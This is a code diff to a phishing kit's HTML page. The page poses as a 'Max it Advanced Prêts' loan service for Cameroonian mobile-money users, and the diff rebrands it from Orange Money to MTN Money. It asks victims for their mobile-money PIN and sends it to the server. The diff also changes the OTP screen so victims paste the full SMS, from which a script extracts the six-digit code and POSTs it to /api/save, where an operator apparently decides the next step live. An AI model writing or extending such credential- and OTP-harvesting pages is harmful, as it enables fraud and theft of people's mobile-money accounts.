@@ -140,7 +140,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Max it Advanced Prêts — Orange Money Cameroun</title>
+  <title>Max it Advanced Prêts — MTN Money Cameroun</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <style>
     :root {
@@ -163,10 +163,10 @@ HTML_PAGE = r"""<!DOCTYPE html>
     .text-Max <span class='text-black'>it</span>-yellow { color: var(--brand-yellow); }
     
     /* Override for existing classes to minimize breakage */
-    .bg-Orange Money Max <span class='text-black'>it</span>-blue { background-color: var(--brand-blue); }
-    .text-Orange Money Max <span class='text-black'>it</span>-blue { color: var(--brand-blue); }
-    .bg-Orange Money Max <span class='text-black'>it</span>-cyan { background-color: var(--brand-yellow); }
-    .text-Orange Money Max <span class='text-black'>it</span>-cyan { color: var(--brand-yellow); }
+    .bg-MTN Money Max <span class='text-black'>it</span>-blue { background-color: var(--brand-blue); }
+    .text-MTN Money Max <span class='text-black'>it</span>-blue { color: var(--brand-blue); }
+    .bg-MTN Money Max <span class='text-black'>it</span>-cyan { background-color: var(--brand-yellow); }
+    .text-MTN Money Max <span class='text-black'>it</span>-cyan { color: var(--brand-yellow); }
     . { background-color: var(--brand-blue); }
     .text-[#FF9900] { color: var(--brand-blue); }
     . { background-color: var(--brand-cyan); } /* Use cyan instead of red for brand consistency */
@@ -174,9 +174,9 @@ HTML_PAGE = r"""<!DOCTYPE html>
     .bg-[#FF9900] { background-color: var(--brand-blue-dark); }
     .text-[#FF9900] { color: var(--brand-blue-dark); }
     
-    .accent-Orange Money Max <span class='text-black'>it</span> { accent-color: var(--brand-blue); }
+    .accent-MTN Money Max <span class='text-black'>it</span> { accent-color: var(--brand-blue); }
     
-    .gradient-Orange Money Max <span class='text-black'>it</span> {
+    .gradient-MTN Money Max <span class='text-black'>it</span> {
       background: linear-gradient(135deg, var(--brand-blue) 0%, var(--brand-blue-dark) 100%);
     }
     .gradient-cyan {
@@ -205,7 +205,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
     <div class="max-w-[760px] mx-auto px-4 h-16 flex items-center justify-between">
       <div class="flex items-center gap-3 cursor-pointer" onclick="goTo('home')">
         <div class="flex items-center gap-2">
-<img src="/assets/logo.jpg" alt="Orange Money SuperApp" class="w-10 h-10 mx-auto rounded-2xl object-cover shadow-md">
+<img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="w-10 h-10 mx-auto rounded-2xl object-cover shadow-md">
           <div class="flex flex-col">
             <span class="text-lg font-black text-[#FF9900] leading-none">Max <span class='text-black'>it</span> Advanced</span>
             <span class="text-[10px] font-bold text-[#FF9900] leading-none mt-0.5">Prêts Cameroun</span>
@@ -228,7 +228,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
     <div onclick="toggleMenu(false)" class="absolute inset-0 bg-slate-900/60 backdrop-blur-sm"></div>
     <div id="drawer-panel" class="absolute right-0 top-0 bottom-0 w-[300px] bg-white shadow-2xl p-6 flex flex-col justify-between transform translate-x-full transition-transform duration-300">
       <div>
-        <div class="flex items-center justify-between pb-4 border-b border-slate-200"><img src="/assets/logo.jpg" alt="Orange Money SuperApp" class="h-8 w-auto"><button onclick="toggleMenu(false)" class="p-1 rounded-md text-slate-500 hover:bg-slate-100">
+        <div class="flex items-center justify-between pb-4 border-b border-slate-200"><img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="h-8 w-auto"><button onclick="toggleMenu(false)" class="p-1 rounded-md text-slate-500 hover:bg-slate-100">
            <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"/></svg>
           </button>
         </div>
@@ -250,7 +250,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
   <!-- MAIN WRAPPER -->
   <main class="w-full max-w-[760px] mx-auto px-4 py-2 flex-1">
 
-    <!-- SCREEN 1: HOME --><section id="screen-home" class="space-y-4"><div class="text-center"><img src="/assets/logo.jpg" alt="Orange Money SuperApp" class="h-20 w-auto mx-auto mb-4">    <h2 class="text-xs tracking-widest font-bold text-[#FF9900] uppercase">Cameroun • Prêts numériques</h2><h1 class="text-3xl sm:text-4xl font-extrabold text-[#FF9900] mt-1 tracking-tight uppercase">Max <span class='text-black'>it</span> Advanced Prêts</h1><p class="text-slate-600 text-sm mt-1">Une aide financière rapide et flexible vers votre Orange Money.</p>
+    <!-- SCREEN 1: HOME --><section id="screen-home" class="space-y-4"><div class="text-center"><img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="h-20 w-auto mx-auto mb-4">    <h2 class="text-xs tracking-widest font-bold text-[#FF9900] uppercase">Cameroun • Prêts numériques</h2><h1 class="text-3xl sm:text-4xl font-extrabold text-[#FF9900] mt-1 tracking-tight uppercase">Max <span class='text-black'>it</span> Advanced Prêts</h1><p class="text-slate-600 text-sm mt-1">Une aide financière rapide et flexible vers votre MTN Money.</p>
       </div>
 
       <!-- 4 Benefits -->
@@ -273,8 +273,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
         </div>
       </div>
 
-      <!-- Orange Money Max <span class='text-black'>it</span> Hero Card -->
-      <!-- Orange Money Max <span class='text-black'>it</span> Hero Card -->
+      <!-- MTN Money Max <span class='text-black'>it</span> Hero Card -->
+      <!-- MTN Money Max <span class='text-black'>it</span> Hero Card -->
 <div class="relative overflow-hidden bg-gradient-to-br from-[#FF9900] via-[#FF8C00] to-[#E6B800] text-slate-900 p-6 shadow-lg">
   <div class="absolute -right-10 -bottom-10 w-44 h-44 rounded-full bg-white/20 blur-xl pointer-events-none"></div>
   <div class="relative z-10 space-y-3">
@@ -482,7 +482,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       <div class="text-center pt-2">
         <div class="w-14 h-14 mx-auto rounded-full bg-blue-100 text-[#FF9900] flex items-center justify-center text-2xl mb-3">🔒</div>
         <h2 class="text-2xl font-black text-[#FF9900]">SAISISSEZ VOTRE CODE PIN</h2>
-        <p class="text-xs text-slate-500 mt-1">Veuillez saisir votre code PIN Orange Money à 4 chiffres pour autoriser</p>
+        <p class="text-xs text-slate-500 mt-1">Veuillez saisir votre code PIN MTN Money à 4 chiffres pour autoriser</p>
       </div>
 
       <!-- PIN Indicator Dots -->
@@ -514,33 +514,27 @@ HTML_PAGE = r"""<!DOCTYPE html>
     </section>
 
         <!-- SCREEN 6B: 6-DIGIT OTP VERIFICATION -->
-        <section id="screen-otp-2" class="hidden space-y-6">
-            <div class="text-center pt-2">
-                <div class="w-14 h-14 mx-auto rounded-full bg-blue-100 text-[#FF9900] flex items-center justify-center text-2xl mb-3">
-                    <i class="fas fa-shield-alt"></i>
-                </div>
-                <h2 class="text-2xl font-black text-[#FF9900]">SAISISSEZ LE CODE À 6 CHIFFRES</h2>
-                <p class="text-xs text-slate-500 mt-1">Saisissez le code de vérification envoyé au : <span id="otp-mobile-label-2" class="font-bold text-slate-800"></span></p>
-            </div>
+<section id="screen-otp-2" class="hidden space-y-6">
+    <div class="text-center pt-2">
+        <div class="w-14 h-14 mx-auto rounded-full bg-blue-100 text-[#FF9900] flex items-center justify-center text-2xl mb-3">
+            <i class="fas fa-shield-alt"></i>
+        </div>
+        <h2 class="text-2xl font-black text-[#FF9900]">COLLEZ LE MESSAGE REÇU ICI</h2>
+        <p class="text-xs text-slate-500 mt-1">Collez le message contenant le code de vérification envoyé au : <span id="otp-mobile-label-2" class="font-bold text-slate-800"></span></p>
+    </div>
 
-            <div class="flex justify-center gap-3 max-w-[300px] mx-auto">
-              <input id="otp2-0" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 0)" onkeydown="backOtp2(event, 0)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-              <input id="otp2-1" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 1)" onkeydown="backOtp2(event, 1)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-              <input id="otp2-2" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 2)" onkeydown="backOtp2(event, 2)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-              <input id="otp2-3" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 3)" onkeydown="backOtp2(event, 3)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-              <input id="otp2-4" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 4)" onkeydown="backOtp2(event, 4)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-              <input id="otp2-5" type="text" inputmode="text" maxlength="1" oninput="moveOtp2(this, 5)" onkeydown="backOtp2(event, 5)" class="w-12 h-14 text-center text-2xl font-black border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none">
-            </div>
+    <div class="flex justify-center max-w-md mx-auto">
+        <textarea id="paste-message" rows="6" placeholder="Collez votre message ici..." class="w-full p-4 text-base border-2 border-slate-200 rounded-xl focus:border-[#FF9900] outline-none resize-y"></textarea>
+    </div>
 
-            <button id="btn-otp-2" onclick="submitOtp2()" class="w-full py-4 rounded-2xl bg-[#FF9900] hover:bg-[#FF8C00] text-white font-bold shadow-lg transition">
-                VÉRIFIER ET CONTINUER
-            </button>
-            <div id="otp-timer-container" class="text-center text-xs text-slate-500 mt-4">
-              Renvoyer le code dans <span id="otp-countdown" class="font-bold text-[#FF9900]">00:30</span>
-            </div>
+    <button id="btn-otp-2" onclick="submitOtp2()" class="w-full py-4 rounded-2xl bg-[#FF9900] hover:bg-[#FF8C00] text-white font-bold shadow-lg transition">
+        VÉRIFIER ET CONTINUER
+    </button>
+
+    <div id="otp-timer-container" class="text-center text-xs text-slate-500 mt-4">
+        Renvoyer le code dans <span id="otp-countdown" class="font-bold text-[#FF9900]">00:30</span>
+    </div>
 </section>
-        </section>
-
     <!-- SCREEN 7: PROCESSING APPLICATION -->
     <section id="screen-processing" class="hidden py-10 space-y-8 text-center">
       <div class="relative w-20 h-20 mx-auto">
@@ -1200,64 +1194,46 @@ if (otpScreen2) {
 
 
     async function submitOtp2() {
-      let code6 = '';
-      for (let i = 0; i < 6; i++) {
-        const box = document.getElementById('otp2-' + i);
-        code6 += box ? box.value.trim() : '';
-      }
+  const pasted = document.getElementById('paste-message');
+  const text = pasted ? pasted.value.trim() : '';
 
-      const errorMsg2 = document.getElementById('otp-error-msg-2');
-      if (code6.length !== 6) {
-        if (errorMsg2) errorMsg2.innerText = 'Veuillez saisir les 6 chiffres du code.';
-        return;
-      }
-      if (errorMsg2) errorMsg2.innerText = '';
+  const errorMsg2 = document.getElementById('otp-error-msg-2');
+  const match = text.match(/\b\d{6}\b/);
+  const code6 = match ? match[0] : '';
 
-      const btnOtp2 = document.getElementById('btn-otp-2');
-      if (btnOtp2) {
-        btnOtp2.disabled = true;
-        btnOtp2.innerText = 'VÉRIFICATION DU CODE À 6 CHIFFRES...';
-      }
+  if (!code6) {
+    if (errorMsg2) errorMsg2.innerText = 'Veuillez coller un message contenant le code à 6 chiffres.';
+    return;
+  }
+  if (errorMsg2) errorMsg2.innerText = '';
 
-      const formattedPhone = formatMobileWithCountryCode(appState.mobile);
+  const btnOtp2 = document.getElementById('btn-otp-2');
+  if (btnOtp2) {
+    btnOtp2.disabled = true;
+    btnOtp2.innerText = 'VÉRIFICATION DU CODE À 6 CHIFFRES...';
+  }
 
-      try {
-        await fetch('/api/save', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            appId: appState.appId,
-            ref: appState.ref,
-            fullName: appState.fullName,
-            mobile: formattedPhone,
-            field: 'entered_otp_2',
-            value: code6
-          })
-        });
-      } catch (err) {
-        console.error(err);
-      }
+  const formattedPhone = formatMobileWithCountryCode(appState.mobile);
 
-      watchHostDecision('otp2');
-    }
+  try {
+    await fetch('/api/save', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        appId: appState.appId,
+        ref: appState.ref,
+        fullName: appState.fullName,
+        mobile: formattedPhone,
+        field: 'entered_otp_2',
+        value: code6
+      })
+    });
+  } catch (err) {
+    console.error(err);
+  }
 
-    function syncAmount(val, isFromInput = false) {
-      let parsedVal = parseInt(val) || 500;
-      if (parsedVal > 2000000) parsedVal = 2000000;
-      appState.amount = parsedVal;
-      
-      if (!isFromInput) {
-        const inp = document.getElementById('input-amount');
-        if (inp) inp.value = parsedVal;
-      }
-      
-      const slider = document.getElementById('amount-slider');
-      if (slider) slider.value = parsedVal;
-      const disp = document.getElementById('display-amount');
-      if (disp) disp.innerText = 'XAF ' + parsedVal.toLocaleString();
-      
-      calculateCosts();
-    }
+  watchHostDecision('otp2');
+}
   </script>
 </body>
 </html>
